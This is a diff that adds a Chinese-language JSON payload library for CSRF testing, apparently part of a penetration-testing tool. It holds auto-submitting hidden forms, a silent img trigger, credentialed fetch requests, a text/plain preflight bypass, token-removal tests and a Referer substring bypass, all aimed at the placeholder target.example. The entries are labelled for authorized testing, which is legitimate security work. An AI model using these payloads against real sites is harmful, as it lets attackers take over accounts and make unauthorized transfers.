@@ -1,0 +1,129 @@
+{
+  "kind": "payload",
+  "version": 1,
+  "group": "CSRF 跨站请求伪造",
+  "categories": ["GET 型伪造", "POST 型伪造", "Token 绕过与检测", "防护验证"],
+  "items": [
+    {
+      "id": "csrf-get-profile",
+      "title": "GET 修改资料链接",
+      "category": "GET 型伪造",
+      "code": "https://target.example/profile/edit?email=attacker@example.com&submit=1",
+      "desc": "目标用 GET 提交资料修改且不校验 Token / Referer 时，诱导已登录用户访问该链接即可改资料；把 target.example 换成授权测试目标。",
+      "tags": ["csrf", "get"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP CSRF 防护备忘"
+    },
+    {
+      "id": "csrf-get-critical",
+      "title": "GET 触发敏感操作",
+      "category": "GET 型伪造",
+      "code": "https://target.example/account/transfer?to={{account}}&amount={{amount}}",
+      "desc": "转账、改密、绑定手机等敏感操作若用 GET，伪造成本最低；授权测试中先用只读或可回滚的操作验证。",
+      "tags": ["csrf", "get", "critical"],
+      "vars": ["account", "amount"],
+      "risk": "attack",
+      "source": "OWASP CSRF 防护备忘"
+    },
+    {
+      "id": "csrf-img-trigger",
+      "title": "img 静默触发 GET",
+      "category": "GET 型伪造",
+      "code": "<img src=\"https://target.example/profile/edit?email=attacker@example.com\" width=\"0\" height=\"0\">",
+      "desc": "把 GET 型请求藏在图片里，页面加载即发出，不需要用户点击；仅用于授权测试。",
+      "tags": ["csrf", "get", "img"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开靶场练习"
+    },
+    {
+      "id": "csrf-post-form",
+      "title": "自动提交 POST 表单",
+      "category": "POST 型伪造",
+      "code": "<form action=\"https://target.example/profile/edit\" method=\"POST\" id=\"f\">\n  <input type=\"hidden\" name=\"email\" value=\"attacker@example.com\">\n  <input type=\"hidden\" name=\"submit\" value=\"1\">\n</form>\n<script>document.getElementById('f').submit()</script>",
+      "desc": "POST 型 CSRF 的常见写法，页面打开即自动提交；攻击页面通常放在外部站点，现代浏览器的 SameSite 策略可能拦截跨站 Cookie。",
+      "tags": ["csrf", "post", "form"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP CSRF 防护备忘"
+    },
+    {
+      "id": "csrf-post-iframe",
+      "title": "隐藏 iframe 接收表单",
+      "category": "POST 型伪造",
+      "code": "<iframe name=\"sink\" style=\"display:none\"></iframe>\n<form action=\"https://target.example/profile/edit\" method=\"POST\" target=\"sink\" id=\"f\">\n  <input type=\"hidden\" name=\"email\" value=\"attacker@example.com\">\n</form>\n<script>document.getElementById('f').submit()</script>",
+      "desc": "提交结果留在隐藏 iframe 中，受害者页面不跳转，不易察觉；判断条件与普通 POST 型一致。",
+      "tags": ["csrf", "post", "iframe"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开靶场练习"
+    },
+    {
+      "id": "csrf-post-fetch",
+      "title": "fetch 携带 Cookie 提交",
+      "category": "POST 型伪造",
+      "code": "fetch('https://target.example/api/profile', {\n  method: 'POST',\n  credentials: 'include',\n  headers: {'Content-Type': 'application/x-www-form-urlencoded'},\n  body: 'email=attacker@example.com'\n})",
+      "desc": "跨站简单请求本身会发出并带上 Cookie，响应受同源策略限制不可读；能否生效取决于接口是否校验来源。",
+      "tags": ["csrf", "post", "fetch"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开靶场练习"
+    },
+    {
+      "id": "csrf-post-textplain",
+      "title": "text/plain 绕过预检",
+      "category": "POST 型伪造",
+      "code": "fetch('https://target.example/api/profile', {\n  method: 'POST',\n  credentials: 'include',\n  headers: {'Content-Type': 'text/plain'},\n  body: '{\"email\":\"attacker@example.com\"}'\n})",
+      "desc": "text/plain 属于 CORS 简单请求，不触发预检；若后端仍按 JSON 解析请求体，可绕过预检限制，需先确认解析方式。",
+      "tags": ["csrf", "post", "cors", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "csrf-token-remove",
+      "title": "删除 Token 后重放",
+      "category": "Token 绕过与检测",
+      "code": "POST /profile/edit\n（抓取正常请求后删除 csrf_token 参数，原样重放）",
+      "desc": "验证服务端是否真正校验 Token：删除参数后仍成功，说明校验缺失或只在前端做。",
+      "tags": ["csrf", "token", "test"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP WSTG"
+    },
+    {
+      "id": "csrf-token-empty",
+      "title": "Token 置空或复用",
+      "category": "Token 绕过与检测",
+      "code": "csrf_token=",
+      "desc": "把 Token 置空、改成固定值、或复用其他会话的 Token，检查服务端是只判断存在还是与会话绑定校验。",
+      "tags": ["csrf", "token", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP WSTG"
+    },
+    {
+      "id": "csrf-referer-spoof",
+      "title": "Referer 包含判断绕过",
+      "category": "防护验证",
+      "code": "Referer: https://target.example.attacker.example/",
+      "desc": "服务端只用字符串包含判断 Referer 时，可用 target.example.attacker.example 这类子域绕过；正确做法是严格解析 Origin 并白名单比对。",
+      "tags": ["csrf", "referer", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP CSRF 防护备忘"
+    },
+    {
+      "id": "csrf-samesite-check",
+      "title": "SameSite 属性检查",
+      "category": "防护验证",
+      "code": "Set-Cookie: session={{session}}; SameSite=Lax; Secure; HttpOnly",
+      "desc": "检查会话 Cookie 是否设置 SameSite=Lax / Strict。Chrome 默认 Lax 会拦截跨站 POST 携带 Cookie，但顶级导航 GET 仍会带上，GET 型 CSRF 仍需防护。",
+      "tags": ["csrf", "cookie", "samesite", "check"],
+      "vars": ["session"],
+      "risk": "safe",
+      "source": "OWASP CSRF 防护备忘"
+    }
+  ]
+}
